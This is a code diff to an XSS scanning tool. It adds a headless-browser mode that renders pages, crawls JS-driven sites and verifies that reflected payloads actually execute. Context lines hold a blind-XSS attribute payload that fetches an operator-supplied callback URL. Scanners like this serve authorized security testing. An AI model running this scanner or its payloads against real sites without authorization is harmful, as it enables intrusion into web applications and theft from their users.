@@ -12,6 +12,7 @@ import { normalizeUrl } from './utils/url.js';
 import { configureRequests } from './core/requester.js';
 import { extractForms } from './core/parser.js';
 import { setExtraPayloads } from './core/generator.js';
+import { launchBrowser, renderPage, verifyXss, crawlRendered } from './modules/browser.js';
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 
@@ -52,6 +53,7 @@ function parseArgs(argv) {
     } else if (arg === '--cookie') args.cookie = argv[++i];
     else if (arg === '--delay') args.delay = Number(argv[++i]);
     else if (arg === '--blind') args.blind = argv[++i];
+    else if (arg === '--browser') args.browser = true;
     else if (arg === '-h' || arg === '--help') args.help = true;
     else if (!arg.startsWith('-')) args.positionals.push(arg);
   }
@@ -99,6 +101,9 @@ Options:
   --cookie <string>      Cookie header value (e.g. --cookie "session=abc")
   --delay <ms>           Delay between requests (politeness/rate limiting)
   --blind <callback-url> Add blind XSS callback payloads (you host the callback endpoint)
+  --browser              Use headless Chromium: JS-rendered crawling, rendered-DOM
+                         discovery, and live verification that payloads execute.
+                         Requires: npm install playwright && npx playwright install chromium
   -h, --help             Show this help
 
 Only use against systems you are authorized to test.`);
@@ -198,10 +203,18 @@ async function main() {
     setExtraPayloads('attribute', [`"><img src=x onerror="fetch('${args.blind}')">`]);
   }
 
+  let browserSession = null;
+  if (args.browser) {
+    console.log('[*] Browser mode: launching headless Chromium...');
+    browserSession = await launchBrowser();
+  }
+
   let pages;
   if (args.crawlPages > 0) {
-    console.log(`[*] Crawling up to ${args.crawlPages} same-origin page(s)...`);
-    pages = await crawl(args.url, { maxPages: args.crawlPages });
+    console.log(`[*] Crawling up to ${args.crawlPages} same-origin page(s)${args.browser ? ' (JS-rendered)' : ''}...`);
+    pages = args.browser
+      ? await crawlRendered(browserSession.browser, args.url, { maxPages: args.crawlPages })
+      : await crawl(args.url, { maxPages: args.crawlPages });
     if (pages.length === 0) throw new Error('Crawl failed: no pages could be fetched');
     console.log(`[*] Crawled ${pages.length} page(s): ${pages.map((p) => p.url).join(', ')}`);
   } else {
@@ -219,13 +232,31 @@ async function main() {
   const allDomFindings = [];
   let hiddenBudget = args.hiddenPages;
   for (const page of pages) {
-    const result = await scanPage(page, args, wordlist, hiddenBudget);
+    let effective = page;
+    if (args.browser && !page.body) {
+      console.log(`[*] Rendering ${page.url} in browser...`);
+      const rendered = await renderPage(browserSession.browser, page.url);
+      if (rendered) {
+        effective = { ...page, ok: true, status: 200, headers: { 'content-type': 'text/html' }, body: rendered.html };
+      }
+    }
+    const result = await scanPage(effective, args, wordlist, hiddenBudget);
     if (result.hiddenProbed) hiddenBudget--;
     pageResults.push(result);
     allDomFindings.push(...result.domFindings);
   }
 
   const allReflected = pageResults.flatMap((r) => r.scanResults);
+  if (args.browser) {
+    for (const r of allReflected) {
+      if (r.vulnerable && r.method !== 'POST' && /^https?:\/\//.test(r.url)) {
+        r.verified = await verifyXss(browserSession.browser, r.url);
+        if (r.verified) console.log(`[+] Verified in browser (payload executed): ${r.url}`);
+        else console.log(`[?] Reflected but did not execute in browser: ${r.url}`);
+      }
+    }
+  }
+  if (browserSession) await browserSession.close();
   const vulnerable = allReflected.filter((r) => r.vulnerable);
   const hiddenCount = pageResults.reduce((n, r) => n + r.hiddenFindings.length, 0);
   console.log(`\n[*] Scan complete: ${pageResults.length} page(s), ${vulnerable.length} reflected XSS, ${hiddenCount} hidden param(s), ${allDomFindings.length} DOM finding(s)`);
@@ -257,6 +288,7 @@ async function main() {
         jsParams: pageResults.reduce((n, r) => n + r.discovered.jsParams.length, 0),
         hiddenParams: hiddenCount,
         reflectedVulnerable: vulnerable.length,
+        verifiedXss: allReflected.filter((r) => r.verified).length,
         domFindings: allDomFindings.length,
       },
       pages: pageResults.map((r) => ({
